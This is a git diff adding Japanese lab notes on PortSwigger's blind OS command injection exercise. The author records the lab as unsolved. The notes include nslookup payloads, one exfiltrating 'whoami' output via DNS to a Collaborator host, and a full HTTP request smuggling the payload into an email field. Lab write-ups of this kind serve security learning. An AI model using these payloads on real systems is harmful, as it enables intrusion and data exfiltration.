@@ -118,3 +118,36 @@ Accept-Encoding: gzip, deflate
 Accept-Language: ja,en-US;q=0.9,en;q=0.8
 Connection: close
 ```
+
+## Blind OS command injection with out-of-band interaction
+解けていない。
+pro版にあるBurp Collaborator client機能を使う解説だった。
+
+||nslookup+<collaboratorのURL>||
+||nslookup+`whoami`.<collaboratorのURL>||
+
+```
+POST /feedback/submit HTTP/1.1
+Host: ac901f9d1f05c5a2c02f3c110067007d.web-security-academy.net
+Cookie: session=ve8Ku5A9o5hicNtxucfPFfpsXChGSEik
+Content-Length: 88
+Sec-Ch-Ua: " Not A;Brand";v="99", "Chromium";v="100", "Google Chrome";v="100"
+Sec-Ch-Ua-Mobile: ?0
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/100.0.4896.127 Safari/537.36
+Sec-Ch-Ua-Platform: "macOS"
+Content-Type: application/x-www-form-urlencoded
+Accept: */*
+Origin: https://ac901f9d1f05c5a2c02f3c110067007d.web-security-academy.net
+Sec-Fetch-Site: same-origin
+Sec-Fetch-Mode: cors
+Sec-Fetch-Dest: empty
+Referer: https://ac901f9d1f05c5a2c02f3c110067007d.web-security-academy.net/feedback
+Accept-Encoding: gzip, deflate
+Accept-Language: ja,en-US;q=0.9,en;q=0.8
+Connection: close
+
+csrf=iDnIWDb1BXUX2ouFF3LVNSVfPRWXDk1o&name=d&email=a%40gmail.com||nslookup+<collaboratorのURL>||&subject=sss&message=aaa
+```
+
+
+
